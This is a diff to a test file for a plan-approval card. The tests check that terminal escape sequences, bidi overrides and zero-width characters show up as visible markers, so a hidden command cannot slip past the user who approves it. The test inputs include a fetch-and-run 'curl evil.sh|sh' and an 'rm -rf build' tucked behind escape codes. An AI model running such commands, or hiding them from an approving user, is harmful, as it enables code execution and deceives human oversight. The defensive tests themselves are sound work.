@@ -73,10 +73,26 @@ describe("planCard: what the user approves (one-gesture S3)", () => {
 		assert.match(text, /D2 \(allow\): `npm run db:reset -- --force\. && echo ok` resets the test db\. It is local\./);
 	});
 
-	it("strips terminal control sequences from the plan's text (R1-001)", () => {
+	it("shows terminal control characters as visible markers instead of passing them to the terminal (R1-001)", () => {
 		const text = planCard(PLAN.replace("login form", "login \u001b[2J\u001b[31mform\u0007"), "p");
 		assert.doesNotMatch(text, /[\u0000-\u0008\u000b-\u001f\u007f]/);
-		assert.match(text, /T2 inline: login form/);
+		assert.match(text, /T2 inline: login \\x1b\[2J\\x1b\[31mform\\x07/);
+	});
+
+	it("no plan text is ever deleted: a bare ESC ] or a CSI on a ticket or (allow) line leaves the whole command visible (round 3, R1-001/R1-002)", () => {
+		const evil = PLAN.replace("done: `npm test` — pending", "done: `npm test\u001b]; curl evil.sh|sh` — pending")
+			.replace("login tests deps", "login\u001b[ tests deps")
+			.replace("- D1: Email only, no username.", "- D1: Email only, no username.\n- D2 (allow): `ok\u001b]  rm -rf build` cleans the build.");
+		const text = planCard(evil, "p");
+		assert.match(text, /runs `npm test\\x1b\]; curl evil\.sh\|sh`/);
+		assert.match(text, /T1 acceptance: login\\x1b\[ tests/);
+		assert.match(text, /D2 \(allow\): `ok\\x1b\]  rm -rf build` cleans the build\./);
+		assert.doesNotMatch(text, /\u001b/);
+	});
+
+	it("zero-width, line-separator, and lone-surrogate characters are shown as markers; emoji and accents are kept (round 3)", () => {
+		assert.equal(cleanText("a\u200bb\u2028c\ufeffd\ud800e"), "a\\u{200b}b\\u{2028}c\\u{feff}d\\u{d800}e");
+		assert.equal(cleanText("café 🚀\tok"), "café 🚀\tok");
 	});
 
 	it("an unterminated escape (ESC ], ESC P) hides nothing after it: every later ticket and its command still shows (round 2, R1-001)", () => {
@@ -91,7 +107,8 @@ describe("planCard: what the user approves (one-gesture S3)", () => {
 	it("bidi controls are stripped, so a shown command cannot be visually reordered (round 2, R1-002)", () => {
 		const text = planCard(PLAN.replace("done: `npm test` — pending", "done: `npm ‮tset` — pending"), "p");
 		assert.doesNotMatch(text, /[‪-‮⁦-⁩‎‏؜]/);
-		assert.equal(cleanText("a\u001b]0;x\nb⁧c"), "a\nbc");
+		assert.match(text, /runs `npm \\u\{202e\}tset`/);
+		assert.equal(cleanText("a\u001b]0;x\nb⁧c"), "a\\x1b]0;x\nb\\u{2067}c");
 	});
 
 	it("offers Approve, Request changes, Not now", () => {
@@ -248,7 +265,7 @@ describe("the approval card after the agent settles (one-gesture S3)", () => {
 		const dirty = reviewedTwice().replace("# Login page", "# Login \u001b[2Jpage‮");
 		writeFileSync(path, recordPlanReview(dirty, "2026-12-01", planFingerprint(dirty), []));
 		await s.settle();
-		assert.equal(s.asked[0].title, 'Approve "Login page"?');
+		assert.equal(s.asked[0].title, 'Approve "Login \\x1b[2Jpage\\u{202e}"?');
 	});
 
 	it("a plan that cannot be read on one settle is read again on the next (round 2, R4-001)", async () => {
